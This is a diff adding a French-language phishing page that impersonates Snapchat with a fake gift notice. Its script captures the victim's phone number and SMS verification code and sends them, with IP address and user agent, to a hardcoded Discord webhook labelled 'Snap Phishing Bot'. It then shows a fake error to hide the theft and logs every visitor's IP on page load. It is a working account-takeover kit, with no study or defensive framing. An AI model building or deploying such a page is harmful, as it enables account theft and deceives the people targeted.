@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snapchat - Cadeau reçu</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            background: linear-gradient(180deg, #FFFC00 0%, #FFFC00 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 40px;
+            width: 90%;
+            max-width: 400px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+            text-align: center;
+        }
+
+        .snap-logo {
+            width: 70px;
+            height: 70px;
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .snap-logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        h1 {
+            color: #000;
+            font-size: 24px;
+            margin-bottom: 10px;
+            font-weight: bold;
+        }
+
+        .gift-icon {
+            font-size: 50px;
+            margin: 20px 0;
+        }
+
+        .subtitle {
+            color: #666;
+            font-size: 16px;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .input-group label {
+            display: block;
+            color: #333;
+            font-size: 14px;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #ddd;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #FFFC00;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: #000;
+            color: #FFFC00;
+            border: none;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+
+        .btn:hover {
+            transform: scale(1.02);
+        }
+
+        .btn:active {
+            transform: scale(0.98);
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .loading {
+            display: none;
+            margin: 20px 0;
+        }
+
+        .loading.active {
+            display: block;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #000;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-message {
+            display: none;
+            color: #00d26a;
+            font-size: 14px;
+            margin-top: 15px;
+        }
+
+        .terms {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="snap-logo">
+            <img src="logo.png" alt="Snapchat">
+        </div>
+        
+        <div class="gift-icon">🎁</div>
+        <h1>Vous avez reçu un cadeau !</h1>
+        <p class="subtitle">Un ami vous a envoyé un cadeau surprise</p>
+        
+        <form id="phoneForm">
+            <div class="input-group">
+                <label for="phone">Veuillez confirmer votre numéro de téléphone</label>
+                <input type="tel" id="phone" name="phone" placeholder="+33 6 12 34 56 78" required>
+            </div>
+            <button type="submit" class="btn">Continuer</button>
+        </form>
+
+        <form id="codeForm" class="hidden">
+            <div class="input-group">
+                <label for="code">Veuillez confirmer le code que vous avez reçu par SMS</label>
+                <input type="text" id="code" name="code" placeholder="123456" maxlength="6" required>
+            </div>
+            <button type="submit" class="btn">Vérifier</button>
+        </form>
+
+        <div class="loading" id="loading">
+            <div class="spinner"></div>
+            <p style="margin-top: 15px; color: #666;">Vérification en cours...</p>
+        </div>
+
+        <p class="terms">En continuant, vous acceptez nos Conditions d'utilisation et notre Politique de confidentialité</p>
+    </div>
+
+    <script>
+        // CONFIG WEBHOOK DISCORD - Remplace par ton webhook URL
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1511031568108617950/9ojulLzuCGFLuO1tAMnm5LwcyHXSL1V4cm44Oy80GTyjKSMTJLLzFAzDfR-puUo1o-MM';
+        
+        let userPhone = '';
+
+        document.getElementById('phoneForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const phone = document.getElementById('phone').value;
+            userPhone = phone;
+            
+            // Afficher le loading
+            document.getElementById('loading').classList.add('active');
+            
+            // Envoyer au webhook Discord avec ping
+            await sendToDiscord('📱 NOUVEAU NUMÉRO CAPTURÉ', phone, 'phone', true);
+            
+            // Simuler un délai puis passer au formulaire de code
+            setTimeout(() => {
+                document.getElementById('loading').classList.remove('active');
+                document.getElementById('phoneForm').classList.add('hidden');
+                document.getElementById('codeForm').classList.remove('hidden');
+            }, 2000);
+        });
+
+        document.getElementById('codeForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const code = document.getElementById('code').value;
+            
+            // Afficher le loading
+            document.getElementById('loading').classList.add('active');
+            
+            // Envoyer au webhook Discord avec ping
+            await sendToDiscord('🔐 NOUVEAU CODE CAPTURÉ', `Numéro: ${userPhone}\nCode: ${code}`, 'code', true);
+            
+            // Simuler une erreur pour faire croire que ça a échoué
+            setTimeout(() => {
+                document.getElementById('loading').classList.remove('active');
+                alert('Code incorrect. Veuillez réessayer.');
+                document.getElementById('code').value = '';
+            }, 2000);
+        });
+
+        async function sendToDiscord(title, content, type, pingEveryone = false) {
+            const embed = {
+                title: title,
+                description: `${pingEveryone ? '@everyone\n\n' : ''}**${type === 'phone' ? 'Numéro' : 'Informations'}:**\n\`${content}\``,
+                color: type === 'phone' ? 0xFFFC00 : 0x00FF00,
+                timestamp: new Date().toISOString(),
+                footer: {
+                    text: 'Snap Phishing Bot'
+                },
+                fields: [
+                    {
+                        name: '🌐 IP',
+                        value: await getIP(),
+                        inline: true
+                    },
+                    {
+                        name: '⏰ Heure',
+                        value: new Date().toLocaleString('fr-FR'),
+                        inline: true
+                    },
+                    {
+                        name: '👤 User Agent',
+                        value: navigator.userAgent.substring(0, 100) + '...',
+                        inline: false
+                    }
+                ]
+            };
+
+            const payload = {
+                content: pingEveryone ? '@everyone 🚨 **NOUVELLE VICTIME** 🚨' : '👤 Nouvelle interaction',
+                embeds: [embed],
+                username: 'Snap Phishing Bot',
+                avatar_url: 'https://upload.wikimedia.org/wikipedia/fr/a/ad/Snapchat_logo.svg'
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(payload)
+                });
+            } catch (error) {
+                console.error('Erreur webhook:', error);
+            }
+        }
+
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch {
+                return 'Non disponible';
+            }
+        }
+
+        // Récupérer l'IP dès l'arrivée sur la page - SANS PING
+        window.addEventListener('load', async () => {
+            const ip = await getIP();
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: '👤 **Nouvelle visite sur la page** (sans ping)',
+                    embeds: [{
+                        title: '🌐 Visiteur détecté',
+                        description: `IP: \`${ip}\`\nUser Agent: \`${navigator.userAgent.substring(0, 100)}\``,
+                        color: 0x7289DA,
+                        timestamp: new Date().toISOString()
+                    }],
+                    username: 'Snap Phishing Bot'
+                })
+            });
+        });
+    </script>
+</body>
+</html>
